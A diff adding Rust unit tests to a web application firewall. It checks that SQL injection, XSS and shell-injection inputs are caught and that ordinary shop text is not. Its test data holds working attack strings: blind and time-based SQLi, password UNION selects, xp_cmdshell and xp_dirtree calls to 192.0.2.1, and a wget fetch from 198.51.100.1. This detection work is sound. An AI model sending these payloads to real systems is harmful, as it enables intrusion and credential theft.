@@ -32,7 +32,7 @@ fn percent_encode(text: &str) -> String {
 fn in_text(text: &str) -> Option<(WafFindingKind, &'static str)> {
     let as_query = inspect(Some(&format!("q={}", percent_encode(text))), &[], None);
     let as_body = inspect(None, &[("Content-Type", "text/plain")], Some(text));
-    if text.len() * 3 + 2 <= 8_192 {
+    if text.len() * 3 + 2 <= 65_536 {
         assert_eq!(as_query, as_body, "query and body differ for {text:?}");
     }
     as_body
@@ -231,10 +231,61 @@ fn sqli_tautology_is_found_after_other_operands() {
         "(2) or b = 3",
         "5+4^2=21",
         "2^3 + 4^2 = 24",
+        "2^3=8",
+        "4^2=16",
         "(555) 123-4567 or 555-9876",
         "2-3 or 4 -- whichever fits",
         "\"A\" 0011 XOR 0101",
     ]);
+}
+
+#[test]
+fn sqli_waitfor_and_every_form_of_a_number_are_read() {
+    assert_found(SQLI, &[
+        "1 waitfor delay '0:0:5'", "x waitfor/**/delay '0:0:5'", "1 or 1.5=1.5", "1 or 1e5=1e5", "1 or 1E5=1E5",
+        "1 or 1e+5=1e+5", "1 or 1e-5=1e-5", "1 or 0x1f=0x1f",
+    ]);
+    assert_clean(&["waitfor me", "we waitfor the delay", "a delay, waitfor it", "1 waitfor 2"]);
+}
+
+/// What comes before the `;` and after the verb tells a second statement from a list in text.
+#[test]
+fn sqli_second_statements_are_told_from_text() {
+    assert_found(SQLI, &[
+        "a'; delete x", "a'); delete x", "1; select a from b", "1; select 1", "1; delete from users",
+        "1; insert into t", "1; update users set a=1", "1; drop table users",
+    ]);
+    assert_clean(&["l'altro; update me", "1; select a thing", "1; update users now", "1; delete everything", "1; drop it"]);
+}
+
+#[test]
+fn sqli_calls_and_quoted_values_are_read_with_any_argument() {
+    assert_found(SQLI, &[
+        "1 and benchmark(a,md5(1))", "1 and sleep (@x)", "1 and sleep ('5')", "1 and sleep ((select 5))", "x 'a' or 1=1",
+    ]);
+    assert_clean(&["see benchmark((1)+2), 3) and more", "a benchmark(suite, 2024)"]);
+}
+
+#[test]
+fn sqli_every_operator_and_comment_form_is_read() {
+    assert_found(SQLI, &[
+        "1||1=1", "1&&1=1", "1 || 1=1", "1 or 1!=2", "1 or 1<=>1", "1 or 1<>2", "1 or 1<=2", "1 or 22>=1",
+        "1 or 1<22", "1 or 3>2", "x' or a=a-- ", "x' or a=a/**/", "x' or `a b`=`a b`-- ", "x' or a=a#",
+        "1 /*!50000union*/ /*!select*/ 1", "1/**/union/**/select/**/1", "1 union all select 1", "1 union(select 1)",
+    ]);
+    assert_clean(&["1 | 1=1", "1 & 1=1", "1 or 1! 2", "x' or a b-- "]);
+}
+
+/// `@x` is a variable, the end of a mail address is not.
+#[test]
+fn sqli_variables_and_rare_keywords_are_read() {
+    assert_found(SQLI, &[
+        "1; declare @x int", "1; declare @a_b int", "1; select @@version", "1 or @a=@a", "1 or @@version=@@version",
+        "1 or false=false", "1 or null=null", "x' or 1 rlike 1-- ", "x' or 1 regexp 1-- ", "x' or 1 like 1-- ",
+        // Many databases take the backslash as text, so the quote after it ends the string.
+        "x\\' or 1=1-- ",
+    ]);
+    assert_clean(&["lunch at 5; update @ noon", "write to us; update@example.com", "a; insert me@example.com"]);
 }
 
 // ---------------------------------------------------------------- XSS
@@ -317,6 +368,133 @@ fn xss_unlisted_event_handlers_are_found_by_their_value() {
     ] {
         assert_eq!(inspect(None, &xml, Some(body)), None, "{body}");
     }
+}
+
+/// What sqlmap, Acunetix and people ask first, behind a value that need not be a number. Many are
+/// taken from addresses that a public web crawl recorded.
+#[test]
+fn sqli_first_questions_of_scanners_are_found() {
+    assert_found(SQLI, &[
+        "price AND 8859=8859",
+        "price) AND 8859=8859 AND (5=5",
+        "shoes AND 8859=8859-- wXyZ",
+        "shoes || 7=7",
+        "'nvOpzp; AND 1=1 OR (<'\">iKO)),",
+        "-1' OR 3*2<(0+5+717-717) -- ",
+        "-1' OR 2+872-872-1=0+0+0+1 -- ",
+        "-1\" OR 2+481-481-1=0+0+0+1 -- ",
+        "-1 OR 3+717-717-1=0+0+0+1",
+        "1*DBMS_PIPE.RECEIVE_MESSAGE(CHR(99)||CHR(99)||CHR(99),15)",
+        "1'||DBMS_PIPE.RECEIVE_MESSAGE(CHR(98)||CHR(98)||CHR(98),15)||'",
+        "1;exec master..xp_cmdshell 'ping 192.0.2.1'",
+        "1;exec master..xp_dirtree '//192.0.2.1/a'",
+        "504&cHash=9b7b9) AND (SELECT 8859 FROM(SELECT COUNT(*),CONCAT(0x7171717a71,(SELECT (ELT(8859=8859,1))),0x716b,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)",
+        "price AND 5=CONVERT(INT,(SELECT CHAR(113)+CHAR(98)))",
+        "price RLIKE (SELECT (CASE WHEN (5=5) THEN 1 ELSE 0x28 END))",
+        "(CASE WHEN 5=5 THEN 1 ELSE 0 END)",
+        "1 AND ASCII(SUBSTRING((SELECT database()),1,1))>64",
+        "1' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64-- -",
+        "price,(select version())",
+        "1 and length(database())=5",
+        "1' and length(database())=5-- -",
+        "1' and ascii(substr(database(),1,1))>100-- -",
+        "1 and substring(password,1,1)='a'",
+        "1 or left(version(),1)=8",
+        "1' and length(password)>5#",
+        "1' and exists(select * from users)-- -",
+        "1) and not exists(select 1)-- -",
+        "x' || ascii(substr(user(),1,1))>5 || 'x",
+        "price ORDER BY 1-- ",
+        "price' ORDER BY 10-- -",
+        "1 order by 10#",
+        "1' GROUP BY 1,2,3-- -",
+        "admin'--",
+        "admin' -- -",
+        "admin')--",
+        "admin'#",
+        "admin' #",
+        "admin'/*",
+        "admin\"-- ",
+    ]);
+    assert_clean(&[
+        "Order by 12 -- or call us",
+        "Please order by 5 pm",
+        "order by 24.12. #christmas",
+        "in case when it rains",
+        "Gift box (select 3 from the list)",
+        "Shirt (select size(s))",
+        "Shipping from (select country) to (select country)",
+        "Rooms (select (a) or (b))",
+        "between 3 and 4 = open",
+        "a and 1=2",
+        "The dogs'--and the cats'--food",
+        "rock 'n' roll --",
+        "it's 5' #",
+        "TV 55\" - 60\"",
+        "'quoted'--",
+        "xp_cmdshell is off by default",
+        "Kit(select colour)",
+        "3 and left(handed)",
+        "2 or user(s)",
+        "5 and if(you want, call)",
+        "4 or length(cm)",
+        "8 and count(it)!",
+    ]);
+}
+
+/// All of these are titles of Wikipedia, which people also look for in shops.
+#[test]
+fn sqli_words_in_titles_are_text() {
+    assert_clean(&[
+        "The Big Sleep (1946)",
+        "The Big Sleep (1978) DVD",
+        "Sleep (1964)",
+        "European Union Select Committee",
+        "Exiting the European Union Select Committee",
+    ]);
+    assert_found(SQLI, &[
+        "1 and sleep (1946)",
+        "1-sleep (1946)",
+        "sleep (5)",
+        "name div sleep (5)",
+        "sleep(1946)",
+        "name xor sleep (1946)",
+        "1 union select password",
+        "x' union select password",
+        "x' union select password-- ",
+        "name union select password from users",
+        "name union select 1",
+        "name union select user, password",
+        "name union select version()",
+        "name union select @@version",
+        "name union (select password)",
+        "null union select password",
+        "name/**/union/**/select/**/password",
+        "name union select password limit 1",
+    ]);
+}
+
+/// The page puts the input into an attribute, whose quote it closes. No tag is needed then.
+#[test]
+fn xss_handlers_behind_a_quote_need_no_tag() {
+    assert_found(XSS, &[
+        "\" onfocus=alert(1) autofocus=\"",
+        "\"autofocus onfocus=alert(1) x=\"",
+        "blue\" onmouseover=\"alert(1)",
+        "' onclick='alert(1)",
+        "\"/onpointerrawupdate=alert`1` b=\"",
+        "' style=x onanimationend='location=name",
+        "\" onfocus=\"alert&lpar;1&rpar;\" autofocus x=\"",
+        "\" formaction=\"java&#115;cript:alert(1)",
+    ]);
+    assert_clean(&[
+        "He said \"hello\" and onclick=foo is only text",
+        "The \"on sale\" shirts (size = 5) are here",
+        "12\" pipe, 'galvanised', on sale = yes (2 left)",
+        "\"online\"=true \"once\"=(1)",
+        "onfocus=alert(1) in no attribute",
+        "Rock 'n' Roll on Monday = 5 (five)",
+    ]);
 }
 
 #[test]
@@ -411,6 +589,31 @@ fn shell_id_as_a_word_or_a_locale_is_not_a_command() {
     assert_found(SHELL, &["x; id", "x|id", "x\nid\n"]);
 }
 
+/// WooCommerce writes the User-Agent of each visitor into the cookie `sbjs_udata` and into the
+/// checkout form, and error reports carry it in JSON.
+#[test]
+fn an_indonesian_browser_may_send_its_user_agent_in_any_field() {
+    let ua = "Mozilla/5.0 (Linux; U; Android 10; id; RMX2185 Build/QP1A) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/78.0.3904.108 UCBrowser/13.4.0.1306 Mobile Safari/537.36";
+    let feature_phone = "UCWEB/2.0 (MIDP-2.0; U; Adr 4.4.2; id; SM-G7102) U2/1.0.0 UCBrowser/10.9.8";
+    let texts = [ua.to_owned(), feature_phone.to_owned(), format!("vst=1|||uip=(none)|||uag={ua}")];
+    assert_clean(&texts.iter().map(String::as_str).collect::<Vec<_>>());
+    // A shell refuses `word (` as a syntax error, but only where no quote or line end comes between.
+    assert_found(SHELL, &[
+        "Mozilla/5.0 (a; id; b); id; c",
+        "Mozilla/5.0 (a; id; id; b)",
+        "Mozilla/5.0 (a\"; id; \"b)",
+        "Mozilla/5.0 (a'; id; 'b)",
+        "Mozilla/5.0 (a\n; id; b)",
+        "Mozilla/5.0 (a) b; id; c",
+        "Mozilla/5.0 (a; cat /etc/passwd; b)",
+        "x; (a; id; b)",
+        "x && (a; id; b)",
+        "x; if (a; id; b)",
+        "1 (a; id; b)",
+        "$(a; id; b)",
+    ]);
+}
+
 #[test]
 fn shell_nested_substitution_background_jobs_and_socat_are_found() {
     assert_found(SHELL, &[
@@ -501,4 +704,330 @@ fn shell_markdown_code_fences_are_not_backtick_commands() {
         in_text(&flood);
         assert!(started.elapsed().as_secs() < 5, "{unit:?} took {:?}", started.elapsed());
     }
+}
+
+/// A `;` in a cookie starts the next one only if a name and `=` follow.
+#[test]
+fn shell_command_after_a_cookie_is_read_with_its_separator() {
+    let in_cookie = |value: &str| inspect(None, &[("Cookie", value)], None).map(|f| f.0);
+    assert_eq!(in_cookie("a=1;cat /etc/passwd=x"), Some(SHELL));
+    assert_eq!(in_cookie("a=1;cat /etc/passwd"), Some(SHELL));
+    for harmless in ["a=1; cat=2; id=3", "cat /etc/passwd", "a=1; =2", ""] {
+        assert_eq!(in_cookie(harmless), None, "{harmless}");
+    }
+}
+
+#[test]
+fn shell_field_separator_is_the_variable_and_not_the_start_of_another() {
+    assert_found(SHELL, &["abcd$ifs/x", "cat$IFS/etc/hosts", "a${IFS}b", "x=$ifs"]);
+    assert_clean(&["  = $ifsum   ", "the $IFSettings variable"]);
+}
+
+/// After one `&` the name of a command alone may be a URL parameter; after two it is a command.
+#[test]
+fn shell_command_after_a_double_separator_needs_no_argument() {
+    assert_found(SHELL, &["1 && uname", "1 || uname", "photo.png&&netcat"]);
+    assert_clean(&["1 & uname", "cats & bash"]);
+}
+
+/// What follows the name of a command decides whether it is one.
+#[test]
+fn shell_commands_are_told_from_words_by_what_follows() {
+    assert_found(SHELL, &[
+        "x; bash -i", "x; sh", "x|sh;", "x; id", "x; id;", "x; id -u", "x; id\t#", "x; cat /etc/passwd",
+        "x; CAT ../secret", "x; cat /proc/self/environ", "x; cat /var/log/auth.log", "x; nc -e", "x; nc 10",
+        "x; curl `hostname`", "x; curl $HOST", "x; CURL -s", "x; WGET http://198.51.100.1/a",
+    ]);
+    assert_clean(&[
+        "x; bash scripting", "x; id card", "x; id\u{e8} vero", "x; cat food", "x; cat,/etc/", "x; nc state",
+        "x; nc,10", "x; curl $5 off", "x; CURL a.example", "x; wget is a tool",
+    ]);
+}
+
+#[test]
+fn decoding_more_often_than_the_backend_does_not_hide_a_payload() {
+    // SQL reads `1%23` as 1 modulo 23. Decoded once more, `#` starts a comment.
+    assert_found(SQLI, &[
+        "1%23 union select user,pass from users",
+        "1%60 union select 1,2",
+        "1%23 or 1=1",
+    ]);
+    assert_found(XSS, &["<img alt=%22 src=x onerror=alert(1)>"]);
+    let json = r#"{"id":"1%23 union select user,pass from users"}"#;
+    assert_eq!(
+        inspect(None, &[("Content-Type", "application/json")], Some(json)).map(|f| f.0),
+        Some(SQLI),
+    );
+    let query = "id=1%2523+union+select+user,pass+from+users";
+    assert_eq!(inspect(Some(query), &[], None).map(|f| f.0), Some(SQLI));
+}
+
+/// A tag inside a value of another one is read to its end, however many of them there are.
+#[test]
+fn xss_tags_inside_the_value_of_another_tag_are_found_behind_any_padding() {
+    let (pad, flood) = ("x".repeat(600), "<a b='<a c=\"".repeat(100));
+    assert_found(XSS, &[
+        &format!("<a b=\"<img alt='{pad}' src=x onerror=alert(1)>"),
+        &format!("<a b=\"<img alt='{pad}' src=javascript:alert(1)>"),
+        &format!("<a b=\"<img {pad} onabcdef=alert(1)>"),
+        &format!("{flood}<img alt=\"{pad}\" src=x onerror=alert(1)>"),
+        &format!("{flood}\"'><img {pad} src=x onerror=alert(1)>"),
+        // In a value without quotes: a new meaning for its end, and a scheme in one of its parts.
+        &format!("<a b=x<b/c={pad}<b/onabcdef=alert(1) d>"),
+        "<a b=x<b/c=x<b/href=javascript:alert(1) d>",
+        "<a b=x<b/c=x<b/href=&#106;avascript:&#32;alert d>",
+        "<a b=x<b/c=x<b/onabcdef=alert&#40;1) d>",
+        "<a b=c<b d onerror=alert(1)>",
+    ]);
+    assert_clean(&[
+        "<a b=x<b/c=x<b/href=y<b/title=on d>",
+        "<device a='<x online=1' b=c<b/onsale=1 ongoing=yes>",
+        &format!("{flood}{pad} on Monday = closed"),
+    ]);
+}
+
+/// The same text arrives as sent, decoded once or decoded up to three times, depending on where it stands.
+#[test]
+fn every_decoding_of_a_value_is_read_wherever_it_stands() {
+    let one_too_many = "1%23 union select user,pass from users";
+    let part = format!("--b\r\nContent-Disposition: form-data; name=\"id\"\r\n\r\n{one_too_many}\r\n--b--\r\n");
+    let referer = "https://shop.test/?a=1&id=1%23/**/union/**/select/**/user,pass/**/from/**/users";
+    // Sent by jQuery without a content type of its own, and read from `php://input`.
+    let json = r#"{"id":"1%23 union select user,pass from users"}"#;
+    for (headers, body) in [
+        ([("Content-Type", "multipart/form-data; boundary=b")], Some(part.as_str())),
+        ([("Content-Type", "application/x-www-form-urlencoded")], Some("id=1%2523+union+select+user,pass+from+users")),
+        ([("Content-Type", "application/x-www-form-urlencoded")], Some(json)),
+        ([("Cookie", "a=1; id=1%23/**/union/**/select/**/user,pass/**/from/**/users")], None),
+        ([("Referer", referer)], None),
+        ([("User-Agent", one_too_many)], None),
+    ] {
+        assert_eq!(inspect(None, &headers, body).map(|f| f.0), Some(SQLI), "{headers:?} {body:?}");
+    }
+    // From none to three further encodings, and the last one that is followed.
+    let mut value = "1%23 union select user,pass from users".to_owned();
+    for depth in 1..=3 {
+        value = percent_encode(&value);
+        assert_eq!(inspect(Some(&format!("q={value}")), &[], None).map(|f| f.0), Some(SQLI), "{depth} encodings");
+    }
+}
+
+#[test]
+fn an_encoded_address_or_text_is_clean_in_every_decoding() {
+    let texts = [
+        "https://shop.test/s?q=scarpe%20da%20uomo%20%2342&sort=price%20asc&back=%2Fcart%3Fitem%3D1%26or%3D2",
+        "https://l.test/r?u=https%3A%2F%2Fshop.test%2Fs%3Fq%3D38%2520or%252039%2523red%26x%3D%2522new%2522",
+        "Save 20%-30% or 50% - select union jackets from 100% cotton",
+        "{\"q\":\"L'offerta %C3%A8 valida\",\"n\":[1,2],\"t\":\"100%25\"}",
+    ];
+    assert_clean(&texts);
+    for text in texts {
+        let once = percent_encode(text);
+        let twice = percent_encode(&once);
+        for value in [text, &once, &twice] {
+            assert_eq!(inspect(Some(&format!("back={value}")), &[], None), None, "{value}");
+            assert_eq!(inspect(None, &[("Cookie", &format!("a=1; last={value}"))], None), None, "{value}");
+            assert_eq!(in_referer(&format!("https://shop.test/?a+b={value}")), None, "{value}");
+        }
+    }
+}
+
+/// A scan for each decoding is at most four, however the input is built.
+#[test]
+fn the_cost_of_the_decodings_stays_linear() {
+    let time = |unit: &str, len: usize| {
+        let body = format!("%252541{}", unit.repeat(len / unit.len()));
+        (0..3).map(|_| { let start = std::time::Instant::now(); in_text(&body); start.elapsed() }).min().unwrap()
+    };
+    for unit in ["%252525", "' or ", "<a b='<a c=\"", "<b/x=", "<a x=&", "%2527 or ", "%", "%25", "$(", "{{"] {
+        let (short, long) = (time(unit, 15_000), time(unit, 60_000));
+        // Four times the input: a quadratic scan would take sixteen times as long.
+        assert!(long < short * 10 + std::time::Duration::from_millis(50), "{unit:?}: {short:?}, {long:?}");
+    }
+}
+
+#[test]
+fn a_choice_of_two_numbers_with_a_remark_is_not_a_tautology() {
+    assert_clean(&[
+        "3 or 4 -- whichever you have in stock",
+        "38 or 39 #red",
+        "1 or 2\n-- \nAnna",
+    ]);
+    assert_found(SQLI, &["1 or 1-- -", "1 or 1#", "1 or 1 -- "]);
+    assert_clean(&[
+        "\"M\" or 40 -- whichever you have in stock",
+        "(3) or 4 # please call first",
+        "38 or 39 -- and 2 or 3 -- thanks",
+    ]);
+    // A comparison, a quote that the value closes, or a comment that ends the query is no remark.
+    assert_found(SQLI, &[
+        "1 or 1=1 -- whichever you have",
+        "x' or 1 -- whichever you have",
+        "1' or 1 # whichever you have",
+        "1) or 1-- -",
+        "1 or 1--+x",
+        "1 or 1/*",
+    ]);
+}
+
+#[test]
+fn a_long_parameter_does_not_hide_the_ones_behind_it() {
+    for pad in [8_100, 8_200, 20_000] {
+        let query = format!("pad={}&id=1'+or+1=1--+", "a".repeat(pad));
+        assert_eq!(inspect(Some(&query), &[], None).map(|f| f.0), Some(SQLI), "{pad}");
+    }
+}
+
+/// 64 KiB of a query, of a cookie and of another header are read. An address cannot be longer inline.
+#[test]
+fn padding_inside_a_value_does_not_hide_its_end() {
+    for pad in [8_100, 8_200, 60_000] {
+        let pad = "a".repeat(pad);
+        let payload = format!("{pad}' or 1=1-- ");
+        let query = format!("id={}", payload.replace(' ', "+"));
+        assert_eq!(inspect(Some(&query), &[], None).map(|f| f.0), Some(SQLI), "query, {}", pad.len());
+        let cookie = format!("theme=dark; id={payload}; lang=it");
+        assert_eq!(inspect(None, &[("Cookie", &cookie)], None).map(|f| f.0), Some(SQLI), "cookie, {}", pad.len());
+        assert_eq!(in_user_agent(&payload).map(|f| f.0), Some(SQLI), "user agent, {}", pad.len());
+        assert_eq!(in_referer(&format!("https://x.test/?{query}")).map(|f| f.0), Some(SQLI), "referer, {}", pad.len());
+        let many = format!("{}id=1'+or+1=1--+", "a=1&".repeat(pad.len() / 4));
+        assert_eq!(inspect(Some(&many), &[], None).map(|f| f.0), Some(SQLI), "parameters, {}", pad.len());
+    }
+}
+
+#[test]
+fn a_long_query_or_header_of_an_ordinary_visitor_is_clean() {
+    // A saved search, a signed token and the state of a page builder, as shops pass them around.
+    let filter = "filter%5B%5D=taglia+42%2F43+oppure+44,+l%27offerta+%C3%A8+valida+per+tutti+i+prodotti,+anche+scontati+del+20%25+-+30%25+oppure+in+arrivo+a+settembre+(preordine)&".repeat(60);
+    let token = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0_-".repeat(900);
+    let state = percent_encode(&r#"{"sku":"A-1","title":"Scarpe (uomo), 'nuove'","price":39.9,"or":[1,2]},"#.repeat(250));
+    for query in [filter, format!("token={token}"), format!("state={state}")] {
+        assert!((8_192..65_536).contains(&query.len()), "{}", query.len());
+        assert_eq!(inspect(Some(&query), &[], None), None, "{}", &query[..60]);
+        assert_eq!(inspect(None, &[("Cookie", &format!("a=1; {query}"))], None), None, "{}", &query[..60]);
+        assert_eq!(in_referer(&format!("https://shop.test/?{query}")), None, "{}", &query[..60]);
+    }
+}
+
+/// Only the first place of each function name was looked at.
+#[test]
+fn xss_a_harmless_function_name_does_not_hide_the_next_one() {
+    for (first, code) in [("retrieval(1)", "';eval(name)//"), ("xdocument.cookie", "'+document.cookie+'")] {
+        assert_found(WafFindingKind::SyntacticXss, &[code, &format!("{first} {code}")]);
+    }
+    assert_clean(&["medieval(1) and primeval(2) = 3"]);
+}
+
+/// Most sites have their values in the path today, and there they reach the same database and page.
+#[test]
+fn values_in_the_path_are_inspected() {
+    let cfg = WafConfig { enabled: true, ..WafConfig::default() };
+    let inspect = |cfg: &WafConfig, path: &str| {
+        let req = WafRequestView { method: "GET", path, query: None, headers: &[], body: None, is_http10: false };
+        inspect_request(cfg, &req)
+    };
+    for path in [
+        "/product/1'%20OR%20'1'='1",
+        "/product/1%20OR%201=1",
+        "/product/1/**/OR/**/1=1/reviews",
+        "/product/-1%20UNION%20SELECT%201,password%20FROM%20users",
+        "/users/1%2527%2520OR%25201%253D1--%2520",
+        "/users/1;DROP%20TABLE%20users/orders",
+        "/search/%3Cscript%3Ealert(1)%3C/script%3E",
+        "/search/%22%20onfocus=alert(1)%20autofocus=%22",
+        "/hello/%7B%7B7*7%7D%7D",
+        "/ping/127.0.0.1;id",
+        "/ping/$(whoami)/status",
+    ] {
+        assert_eq!(inspect(&cfg, path).map(|f| f.location), Some("path"), "{path}");
+        let excluded = WafConfig { exclude_paths: vec!["/".to_owned()], ..cfg.clone() };
+        assert_eq!(inspect(&excluded, path), None, "{path}");
+    }
+    // Not UTF-8, as old sites send it.
+    assert!(inspect(&cfg, "/caff%e8/1%20AND%20SLEEP(5)").is_some());
+    for path in [
+        "/",
+        "/wiki/Rock_'n'_Roll_(song)",
+        "/wiki/Select_(magazine)",
+        "/wiki/%22Heroes%22_(David_Bowie_album)",
+        "/books/The%20Union%20and%20its%20members%20(1%20of%202)",
+        "/_api/web/lists/getbytitle('Documents')/items(5)",
+        "/odata/People('russell')/Trips(0)",
+        "/cdn-cgi/image/width=80,quality=75/https://shop.example/a%20b.jpg",
+        "/maps/@45.46,9.19,15z/data=!3m1!4b1",
+        "/shop;jsessionid=0A1B2C3D4E5F/cart",
+        "/c++/a+b/50%25%20off%20&%20more",
+        "/files/**/readme.txt",
+    ] {
+        assert_eq!(inspect(&cfg, path), None, "{path}");
+    }
+}
+
+/// Links are often written with `&amp;` where a `&` belongs, and arrive like that.
+#[test]
+fn shell_names_behind_an_escaped_ampersand_are_parameters() {
+    let cfg = WafConfig { enabled: true, ..WafConfig::default() };
+    let found = |query: &str| {
+        let req = WafRequestView { method: "GET", path: "/index.php", query: Some(query), headers: &[], body: None, is_http10: false };
+        inspect_request(&cfg, &req).map(|f| f.fingerprint)
+    };
+    for query in [
+        "view=html&amp;id=1",
+        "option=com_content&amp;view=article&amp;id=52:nec-gravida&amp;catid=35:hot-style&amp;Itemid=75",
+        "view=html&amp%3Bid=1",
+        "view=html&amp%3bid",
+        "view=html&amp;id",
+    ] {
+        assert_eq!(found(query), None, "{query}");
+    }
+    for query in ["cmd=test;id", "x;id=1", "q=a&amp;id=1;id", "q=a%26amp;cat%20/etc/hosts", "camp;id=1"] {
+        assert_eq!(found(query), Some("shell:chained_cmd"), "{query}");
+    }
+}
+
+/// Pages hold links to `javascript:void(0)` and code of a video where an address belongs. Browsers
+/// and search engines ask for them below the page.
+#[test]
+fn broken_links_of_a_site_itself_are_no_attack() {
+    let cfg = WafConfig { enabled: true, ..WafConfig::default() };
+    let found = |path: &str| {
+        let req = WafRequestView { method: "GET", path, query: None, headers: &[], body: None, is_http10: false };
+        inspect_request(&cfg, &req).map(|f| (f.fingerprint, f.location))
+    };
+    for path in [
+        "/javascript:void(0)",
+        "/fr/events/javascript:;",
+        "/javascript:window.external.AddFavorite('https:/shop.test','Shop')",
+        "/taxonomy/term/%3Ciframe%20width=%22720%22%20src=%22/video.test/embed/g2x%22%20frameborder=%220%22%20allowfullscreen%20allow=%22autoplay;%20fullscreen%22%3E%3C/iframe%3E",
+        "/%7B%7B%20item.package_url%20%7D%7D",
+        "/articles/%3Chttp:/www.news.test/a.html%3E",
+        "/wiki/Sing%20and%20Like%20It",
+        "/wiki/Live%20Alone%20and%20Like%20It%20(episode)",
+    ] {
+        assert_eq!(found(path), None, "{path}");
+    }
+    for (path, fingerprint) in [
+        ("/a/%3Ciframe%3E%3C/iframe%3E%3Cscript%3Ealert(1)%3C/script%3E", "xss:script_tag"),
+        ("/a/%3Ciframe%20src=%22javascript:alert(1)%22%3E", "xss:uri_scheme"),
+        ("/a/%3Ciframe%20onload=alert(1)%3E", "xss:event_handler"),
+        ("/a/%3Ca%20href=javascript:alert(1)%3Ex", "xss:uri_scheme"),
+    ] {
+        assert_eq!(found(path), Some((fingerprint, "path")), "{path}");
+    }
+    assert_found(XSS, &["javascript:void(0)", "<iframe src=/video></iframe>"]);
+}
+
+/// An encrypted value in a link, as a shop sends it by mail.
+#[test]
+fn sqli_random_bytes_are_no_query() {
+    let value = "%1D%EA.%3A%D4%9DW%87%F6%F5%19%98%8BO%8E%D8%878%F3%D5%F2E9%EE%9Cx%F1%C1%88%3B%EEY%04%DD%FA%B7%3A%60si%AA%E2%03ML%DE%88h%F8%F5%FB%85%07%89%22%BB%5E%1E%01%3A2%EE%83%7Ff%40+%C8%3E%40%23%A8%18%D7%0AtM";
+    assert_eq!(inspect(Some(&format!("e={value}")), &[], None), None);
+    assert_clean(&[
+        "tY!x\"^9Kd2#pQ", "k3'^.0&V\"S?>", "aZ7'^x9~", "Rw\"^e4[2", "q)8'^4b", "Zk&8w!T'#", "_6\"&^j_T{=gBX3h#KK", "?~;lvn'^5'zAi", "p{4=t\"--", "\u{1}\u{3}M'/*",
+        "T^8B=rC\" ^~6", "]t0r=Kr8'Xh\"^6/K_I9", "J@yH'^'/*;Z", "f4@IaT*'^\"Yv0(D$Q", "6T\"^5(7A1WV0", "vC^6D\"^G(X=[w5", "e4s\"^9>#N", "C1*t'^SBQ(VQ= +", "4^86</4JPy]se",
+    ]);
+    assert_found(SQLI, &[
+        "1'^2", "1'^(select 1)^'", "\u{1}' or 1=1-- ", "a'\n^2", "1'^1^'1", "1'^(1=2)#", "x') ^ 0-- -", "1'^length(database())>5#",
+        "1'^'a", "0'^-1 and 1#", "a@b.test'#", "10%'--", "1'^1=1", "1'^(1)=1-- ", "1^(select 1)", "1^(length(database())=5)", "1^(ascii(substr((select 1),1,1))>5)",
+    ]);
 }
